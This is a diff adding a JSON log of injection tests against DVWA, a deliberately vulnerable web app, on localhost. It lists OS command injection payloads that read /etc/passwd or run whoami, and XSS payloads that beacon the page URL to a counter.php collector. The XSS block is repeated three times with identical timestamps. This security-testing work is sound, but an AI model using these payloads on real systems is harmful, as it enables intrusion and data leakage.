@@ -1,0 +1,42 @@
+[
+    {
+        "url": "http://localhost/dvwa-master/vulnerabilities/exec/",
+        "injection_type": "Osi",
+        "injection": [
+            "| cat /etc/passwd",
+            "; whoami",
+            "|| ls -la"
+        ],
+        "timestamp": "2025-03-22T16:18:51.642781"
+    },
+    {
+        "url": "http://localhost/dvwa-master/vulnerabilities/xss_r/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>fetch('http://localhost/server/counter.php?vul=XssRequestBased&url=' + window.location.href);</script>",
+            "<body onload=\"fetch('http://localhost/server/counter.php?vul=XssRequestBased_Lv2&url=' + encodeURIComponent(location.href))\">\nHello\n</body>",
+            "<svg onload=\"fetch('http://localhost/server/counter.php?vul=XssRequestBased_Lv3&url=' + encodeURIComponent(location.href))\">\n</svg>"
+        ],
+        "timestamp": "2025-03-22T16:18:52.274530"
+    },
+    {
+        "url": "http://localhost/dvwa-master/vulnerabilities/xss_r/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>fetch('http://localhost/server/counter.php?vul=XssRequestBased&url=' + window.location.href);</script>",
+            "<body onload=\"fetch('http://localhost/server/counter.php?vul=XssRequestBased_Lv2&url=' + encodeURIComponent(location.href))\">\nHello\n</body>",
+            "<svg onload=\"fetch('http://localhost/server/counter.php?vul=XssRequestBased_Lv3&url=' + encodeURIComponent(location.href))\">\n</svg>"
+        ],
+        "timestamp": "2025-03-22T16:18:52.274530"
+    },
+    {
+        "url": "http://localhost/dvwa-master/vulnerabilities/xss_r/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>fetch('http://localhost/server/counter.php?vul=XssRequestBased&url=' + window.location.href);</script>",
+            "<body onload=\"fetch('http://localhost/server/counter.php?vul=XssRequestBased_Lv2&url=' + encodeURIComponent(location.href))\">\nHello\n</body>",
+            "<svg onload=\"fetch('http://localhost/server/counter.php?vul=XssRequestBased_Lv3&url=' + encodeURIComponent(location.href))\">\n</svg>"
+        ],
+        "timestamp": "2025-03-22T16:18:52.274530"
+    }
+]
